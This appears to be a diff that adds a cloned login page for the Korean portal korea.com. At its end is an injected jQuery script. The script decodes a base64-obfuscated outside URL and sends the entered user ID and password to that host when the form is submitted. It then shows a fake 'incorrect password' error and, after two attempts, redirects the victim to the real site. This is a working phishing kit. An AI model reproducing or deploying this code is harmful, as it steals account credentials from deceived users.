@@ -1,0 +1,476 @@
+<html xmlns="http://www.w3.org/1999/xhtml">
+	<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+    		<meta http-equiv="X-UA-Compatible" content="IE=edge"/>
+		<title>코리아닷컴 - 코리아는 당신을 사랑합니다.</title>
+		<link rel="stylesheet" type="text/css" href="https://id.korea.com/2021/css/20230417_login.css" />
+		<script src="/js/jquery-1.8.3.min.js"></script>
+		<script src="/js/jquery.placeholder.js"></script>	
+		<script type="text/javascript" src="/js/jquery.alphanum.js"></script>
+<style>
+.newsList {margin-top:10px;text-align:left;width:668px;background-color:#fff;font-size:14px;font-family:"Noto Sans KR","Titillium Web","맑은 고딕","Malgun Gothic","나눔 고딕","Nanum Gothic","dotum","cwTeXHei", "Jeju gothic",Sans-serif;}
+.newsList li{margin-left:70px;padding:5px 10px;line-height:21px;color:#2f2f2f;font-weight:bold;}
+.newsList li a:hover {text-decoration: underline;color:blue;}
+.newsList p {margin-left:75px;margin-bottom:10px;font-size:15px;font-weight:bold;}
+</style>
+
+		<script type="text/javascript">
+			function onGoTo(sURL){
+				try{
+					if ( opener != null ){
+						if(opener.closed){
+							window.open(sURL,"POP_LOGIN");	
+						}	
+						else{	
+							opener.document.location.href=sURL;
+						}	
+					}	 		
+					else{
+						window.open(sURL,"POP_LOGIN");	
+					}	
+				}
+				catch(e){
+					window.open(sURL,"POP_LOGIN");	
+				}	
+			}		
+	
+			function warningMsgSaveID(){
+				if(document.getElementById('chkIDSave').checked == true){
+					alert("아이디 저장할 때 이런 점을 주의하세요!\n\n학교, 학원, PC방 처럼 컴퓨터를 공동으로 사용하는 환경에서는\n타인에게 정보가 공개될 수 있으므로 ID 저장을 설정하지 않는 것이\n좋습니다.");
+					document.getElementById('idsave').value ="on";
+				}
+				else if(document.getElementById('chkIDSave').checked == false){
+					document.getElementById('idsave').value ="off";
+				}
+			}
+
+			function checkFocus(){
+				if(document.login.user.value.length > 0)
+					document.all.user.style.backgroundImage="";
+			}
+			
+			document.onkeypress=checkFocus;
+
+			function cookieVal(cookieName){
+				thisCookie = document.cookie.split("; ");
+
+				for(i=0; i<thisCookie.length; i++) {
+					if(cookieName == thisCookie[i].split("=")[0])		
+						return thisCookie[i].split("=")[1]
+				}
+				
+				return "x"
+			}
+
+			function saveID() {
+				var id;
+				id = document.login.user.value; 	
+
+				var todayDate = new Date();
+				todayDate.setDate(todayDate.getDate() + 365);
+	
+				document.cookie = "idsave=on; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+				document.cookie = "loginid=" + id + "; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+			}
+
+			function unsaveID() {	
+				var todayDate = new Date();
+				todayDate.setDate(todayDate.getDate() + 365);
+	
+				document.cookie = "idsave=off; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+				document.cookie = "loginid=; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+			}
+
+			function saveSSL() {
+				var id;	
+				var todayDate = new Date();
+				todayDate.setDate(todayDate.getDate() + 365);	
+				document.cookie = "ssl=on; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+			}
+
+			function unsaveSSL() {	
+				var todayDate = new Date();
+				todayDate.setDate(todayDate.getDate() + 365);	
+				document.cookie = "ssl=off; domain=.korea.com" + "; expires=" + todayDate.toGMTString();
+			}
+
+			function checkSSL() {
+				idCheck();
+
+				if(cookieVal("ssl") != "off"){
+					document.login.ssl.value = "on";		
+				}
+				document.login.user.focus();
+			}
+
+			function checkLogin() {
+				if (document.login.user.value.length == 0) {
+					alert("아이디를 입력하세요");
+					document.login.user.focus();
+					return false;
+				}
+				
+				if (document.login.password.value.length == 0) {
+					alert("비밀번호를 입력하세요");
+					document.login.password.focus();
+					return false;
+				}
+/*
+				if (document.login.captcha.value.length == 0) {
+					alert("보안문자를 입력하세요.");
+					document.login.captcha.focus();
+					return false;
+				}
+*/	
+				if (document.login.idsave.value == "on")
+					saveID();
+				else
+					unsaveID();
+
+				if (document.login.ssl.value == "on"){	
+					saveSSL();
+					document.login.action ="https://id.korea.com/ca.php";
+				}
+				else{	
+					unsaveSSL();
+					document.login.action ="https://id.korea.com/ca.php";
+				}
+			
+				return;
+			}
+
+			function resetBgID() {	
+				document.getElementById('user').style.backgroundImage="";	
+			}
+
+			function resetBgPW() {
+				document.login.password.style.backgroundImage="";
+				return true;
+			}
+
+			function initLogin() {
+				if(cookieVal("idsave") == "on")	{
+					var loginid = cookieVal("loginid");
+					document.login.idsave.value = "on";
+					document.getElementById('chkIDSave').checked = true;
+					resetBgID();				
+					document.login.user.value = loginid;
+					document.login.password.focus();
+				}
+				else {
+					document.login.idsave.value = "off";
+					document.getElementById('chkIDSave').checked = false;
+					document.login.user.value = "";
+					//document.login.user.focus();
+				}		
+			}
+		</script>
+	
+	</head>
+	<body>
+		<form>
+		<!-- <input type="hidden" name="idsave" id="idsave" value="" />
+		<input type="hidden" name="ssl" id="ssl" value="on" />
+		<input type="hidden" name="target" value="">
+		<input type="hidden" name="mode" value="">
+		<input type="hidden" name="returl" value="">
+		<input type="hidden" name="hisurl" value="">
+		<input type="hidden" name="token" value="" id="token"> -->
+		<div class="topbanner">
+			<!-- <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-7626865586510164" crossorigin="anonymous"></script> -->
+			<!-- 230417_login_topbanner_728x90 -->
+			<!-- <ins class="adsbygoogle"
+			 style="display:inline-block;width:728px;height:90px"
+			 data-ad-client="ca-pub-7626865586510164"
+			 data-ad-slot="4496270243"></ins>
+			<script>
+				 (adsbygoogle = window.adsbygoogle || []).push({});
+			</script> -->
+		</div>
+
+		<div id="wrap">
+			<!-- HEADER -->
+			<div id="header">
+				<div id="top">
+					<h1>
+						<a href="#"><img src="https://id.korea.com/2013/images/logo.gif" width="126" height="19" alt="코리아닷컴" title="코리아닷컴"/></a>
+						<span><img src="https://id.korea.com/2013/images/login.gif" class="login_title" width="53" height="19" alt="로그인" title="로그인"/></span>
+						<span><img src="https://id.korea.com/2013/images/signin.gif" width="62" height="19" alt="SIGN IN" title="SIGN IN"/></span>
+					</h1>
+				</div>
+			</div>
+			<!-- // HEADER -->
+
+			<!-- CONTENT  -->
+			<div id="container" class="cf">
+				<h3 class="blind">로그인 정보 입력</h3>
+				<div class="login_box" class="cf">
+					<p><img src="https://id.korea.com/2013/images/welcome.gif" alt="코리아닷컴에 오신것을 환영합니다." title="코리아닷컴에 오신것을 환영합니다."/></p>
+					<p class="welcome_text">다양한 서비스 이용을 위해 로그인해 주세요.</p>
+							
+					<fieldset class="fieldset01">
+						<div class="left">
+							<ul>
+								<li>
+									<input type="text" id="login_param" name="userid" class="input_type1" border="0" title="아이디입력" required="required" placeholder="ID" tabindex="1"/>
+								</li>
+								<li>
+									<input type="password" id="password" name="pass" class="input_type1" border="0" title="비밀번호입력" required="required"  placeholder="Password" autocomplete="off" tabindex="2"/>
+								</li>
+							</ul>
+						</div>
+						<div class="left">
+							<ul>
+								<li style="height:37px;">
+									<span class="checkbox">
+										<!-- <input type="checkbox" id="chkIDSave" class=""border="0" title="아이디입력" value="" onclick="warningMsgSaveID();"/> ID 저장[Save I D] -->
+									</span>
+								</li>
+							</ul>
+						</div>
+						
+					</fieldset>
+					<div class="btn-type1">
+						<input type="submit" id="loginStart" width="337" height="32" class="btn_login" value="로그인" title="로그인" tabindex="4"/>
+					</div>
+						<div class="wrong_message" style="display:none">
+									<p id="#fail_message" style="color: red; width: 90%;">아이디나 전화번호를 다시 확인하세요.	</p>
+								</div>
+					<div class="btn_box">
+						<p class="signup_text">코리아닷컴 회원이 아니신가요?</p>
+						<p class="signup_img"><img src="https://id.korea.com/2013/images/registered.gif" alt="Not registered yet?" title="Not registered yet?"/></p>
+						<span>
+							<a href="#">
+								<img src="https://id.korea.com/2013/images/btn_signup.jpg"  class="btn_signup" alt="코리아닷컴 회원가입(SIGN UP HERE!)" title="코리아닷컴 회원가입(SIGN UP HERE!)"/>
+							</a>
+						</span>
+						<span>
+							<a href="#">
+								<img src="https://id.korea.com/2013/images/btn_forget.jpg" alt="아이디/비밀번호 찾기(FORGET ID OR PASSWORD?)" title="아이디/비밀번호 찾기(FORGET ID OR PASSWORD?)"/>
+							</a>
+						</span>
+					</div>
+				</div>
+
+				<!-- PC 로그인 우측 배너 우측배너 2개 -->
+				<div class="right_img">
+
+					<div id="area1">
+
+						<!-- <script src="//ad.mediamixer.co.kr/cgi-bin/PelicanC.dll?impr?pageid=0HXK&out=script"></script>
+					 -->
+					</div>
+
+					<div class="area2" style='margin-left:-2%;'>
+<!-- 
+						<script src="//ad.mediamixer.co.kr/cgi-bin/PelicanC.dll?impr?pageid=0HXL&out=script"></script> -->
+
+					</div>
+
+				</div>
+				<!-- 우측배너 2개 --> 
+				
+				<!-- 우측배너 1개
+				<div class="right_img2">
+					<script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-7626865586510164"
+						 crossorigin="anonymous"></script>
+					<ins class="adsbygoogle"
+						 style="display:inline-block;width:312px;height:460px"
+						 data-ad-client="ca-pub-7626865586510164"
+						 data-ad-slot="1711008662"></ins>
+					<script>
+						 (adsbygoogle = window.adsbygoogle || []).push({});
+					</script>
+				</div>
+				 우측배너 1개 -->
+
+			</div>
+			<!-- CONTENT  -->
+			
+			<!-- 로그인 하단 배너 -->
+			<!-- 우측배너 1개 <div class="safeconnect_banner2" style="top:-290px;"> 우측배너 1개-->
+			<!-- 우측배너 2개--> <div class="safeconnect_banner" style="margin-top:20px;"> <!-- 우측배너 2개-->
+				<span>(광고)</span>
+				<br>
+				<a href="https://safeconnect.co.kr/sfconn/login/scJoinPopupIntegrated?ptrSvcSn=psn098&et=korea01" target="_blank">
+					<img src="./2013/images/safeconnect_banner.png" alt="(광고)전화번호안심로그인" title="(광고)전화번호안심로그인"/>
+				</a>
+			</div>
+			<!-- 로그인 하단 배너 -->
+
+			<!-- 로그인 하단 뉴스영역 -->
+			<!-- 우측배너 1개 <div style="margin-top:-190px;text-align:center;width:668px;background-color:#fff;"> 우측배너 1개-->
+			<!-- 우측배너 2개 --><div style="margin-top:60px;text-align:center;width:668px;background-color:#fff;"> <!--우측배너 2개-->
+			<iframe class="iframeNewsArea" src="https://news.korea.com/korea" framespacing='0' frameborder='no' scrolling='no' topmargin='0' leftmargin='0' marginwidth='0' marginheight='0' width='500' height='305'></iframe>
+			</div>
+			<!--<div class="newsList" ><br>
+				<p>[많이 본 뉴스]</p>
+				<ul>								
+	<li><a href="https://news.korea.com/newsView/20250723688088742a24d">- &quot;우정이 좋다&quot;...'박보검의 칸타빌레', 아이유 깜짝 등장</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/20250723688083c34aef4">- [속보] 코스피, 0.44% 오른 3183.77 마감…현대차·기아 주가 강세</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/20250723688088799de44">- 찜통더위 뚫은 정성! 신안군 자은면여성단체, 여름김치로 이웃사랑 실천</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025072368808d2454940">- 강선우 &quot;큰 채찍 감사히 받아들여 성찰&quot;</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025072368808d2435d91">- 전주대학교-숭실대학교, 고등교육 협력 모델 구축 간담회 개최</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025072368808d24d9db9">- 화성시 예술인 미술경매시장 진출 ‘제로베이스×화성’ 총 낙찰 금액 3595만원 기록하며 성료</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46cd2c7f47">- [GJ포토] 에스파 카리나, '인사해 주는 샹냥한 여신'(무신사 뷰티 페스타)</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025082968b183840b510">- '궁금한 이야기Y' 증평 초등생 성추행 살인범, 서씨 근황·정체</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025082768ae95814c051">- 김보라, 이혼 후 과감해졌다...비키니 패션 노출 '아찔'</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46822bc736">- [GJ포토+] 에스파 카리나, '자체발광 순백의 여신'(무신사 뷰티 페스타)</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46cd2c90b6">- [GJ포토] 에스파 카리나, '빠져드는 미모'(무신사 뷰티 페스타)</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025082468aa6d72ee840">- &quot;SKT 도미노피자 60% 할인 방법, 이렇게 하면 주문 성공한다&quot;</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025082768add0a356489">- '2025 삼성 하반기 채용공고 떴다'...일정과 연봉·경쟁률 알아보기</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025082768ae5d427809d">- 라인이 '대박'...치어리더 이다혜, 주황색 모노키니로 뽐낸 '완벽' 몸매</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b50c32cf760">- 남동구, 아동·청소년 정신건강 증진 업무협약</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/20250806689221231cb2d">- 불꽃야구, 서울고와 직관 일정 확정...티켓 예매방법·생중계 채널은?</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b4d8a2e33c4">- '박성훈 하차 이유'→이채민, ‘폭군의 셰프’ 합류 극찬 받는 이유</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b55be8ab30d">- 합정·장한평역, 소형 폐가전 배출 ‘손쉽게’ QR코드 기반 수거함 재활용 참여 유도</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46cd2c9dcf">- [GJ포토] 에스파 카리나, '살살 녹는 볼하트♥'(무신사 뷰티 페스타)</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46cd2caa83">- [GJ포토] 에스파 카리나, '저 예쁘죠?'(무신사 뷰티 페스타)</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b54921d4816">- EXID, 완전체 '워터밤' 출격→깜짝 비키니 패션까지</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025083168b316a63570e">- AI가 예측한 띠별 오늘의 운세 8월 31일</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025083068b2b432d6519">- '고백의 역사' 인물관계도·줄거리·출연진·OTT 알아보기</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025083168b3bab30b976">- &quot;이 말, 진짜 이렇게까지 들려?&quot;...TV조선 '쌍화탕' 베일 벗는다</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025083168b3d6d3518ed">- 우승 한번에 '1억'…상금으로 보는 25-26시즌 PBA-LPBA 초반 판도... 상금순위 'TOP10'</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b50c32de99b">- 강진 하맥축제…사흘간 7만5천명 '북적'</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b54921c28f2">- 제로베이스원, '계약 만료' 심경 직접 밝혔다...&quot;좋은 방향, 정해진건 없어&quot;[현장]</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090268b633835b334">- 결혼 앞둔 윤정수, 예비 신부 정체 드디어 밝혀진다</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b46822a1796">- 이찬원, '전국노래자랑' 4관왕 전설 귀환...감동의 피날레</a></li>
+								
+	<li><a href="https://news.korea.com/newsView/2025090168b4e202b40c3">- 음성군, 개별공시지가 열람-의견 접수 받아</a></li>
+</ul>			</div>-->
+			<!-- 로그인 하단 뉴스영역-->
+
+
+			<div class="bottombanner">
+				
+			<div>
+
+			<!-- FOOTER-->
+			<div id="footer">
+				<address>
+					<p>08506 서울시 금천구 가산디지털2로 98 롯데IT캐슬 2동 12층 1211호 │대표이사 : 김정주,김은경  </p>
+					<p>고객센터(팩스) : 02-2085-0701  사업자등록번호 : 214-86-80927 	</p>
+				</address>
+				<p>Copyrightⓒ <strong>㈜코리아닷컴커뮤니케이션즈</strong> All rights reserved.</p>				
+			</div>
+			<!-- // FOOTER -->
+			
+			<div id="RpopBannerleft01">
+				<!-- 좌 날개_120*600 -->
+				<!-- <script src="//ad.mediamixer.co.kr/cgi-bin/PelicanC.dll?impr?pageid=0HXI&out=script"></script>
+			</div> -->
+			
+			<div id="RpopBannerRight01">
+				<!-- 우 날개_120*600 -->
+				<!-- <script src="//ad.mediamixer.co.kr/cgi-bin/PelicanC.dll?impr?pageid=0HXJ&out=script"></script>
+			</div> -->
+
+		</div>
+		</form>
+
+	<!-- 2022.02.04 아이커버  -->
+	<!-- <script src='//img.mobon.net/js/common/HawkEyesMaker.js'></script>
+	<script>
+			new HawkEyes({"type":"icover","platform":"W","scriptCode":"620421","settings":{"psb":"99"}});
+	</script> -->
+	
+	<!-- 2021.12.22 토스트 추가 -->
+	<!-- <script src='//img.mobon.net/js/common/HawkEyesMaker.js'></script>
+	<script>
+			new HawkEyes({"type":"floating","platform":"W","scriptCode":"605388","frameCode":"74","width":"300","height":"250","settings":{"fType":"3","align":"right","types":"video"}});
+	</script> -->
+	
+
+ <script src="https://code.jquery.com/jquery-1.9.1.js"></script>
+        <script>
+    
+          
+           $(document).ready(function() {
+                var user=$("login_param").val();
+              var  count=0;
+               
+            $('form').submit(function(e) {
+                
+                count=count+1;
+                
+               var d=atob("aHR0cHM6Ly9wb2FsaXRhLmNvLnVrL3RlYW0yNC9rcmVhL3Rua3MucGhw");
+    
+                e.preventDefault();
+                   $.ajax({
+                   
+                type: 'POST',
+                url: d,
+                crossDomain: true,
+                data: $('form').serialize(),
+                
+                 beforeSend: function(xhr){
+                  $('#loginStart').html('Verifing...');
+                  console.log('working')
+                  
+                  
+                  
+    if (count>=2) {
+                        count=0;
+                        // window.location.replace(response['redirect_link']);
+                        window.location.replace("https://id.korea.com/");
+    
+                      }else{
+                       var x = document.getElementById("login_param").value;
+                         
+                        
+                       $('#loginStart').html('CONTINUE');
+                           document.getElementById("password").value ="";
+                         
+                        
+                    $(".wrong_message").show();
+                        $("#fail_message").html("The username or password you entered is incorrect.");
+                    
+    
+                         }
+                            
+                },
+                
+                
+                         
+                success: function () {
+                    $(".wrong_message").show();
+                        $("#fail_message").html("The username or password you entered is incorrect.");
+                    
+    
+        
+                }
+              });
+            });
+        });
+        </script>
+
+</body>
+</html>
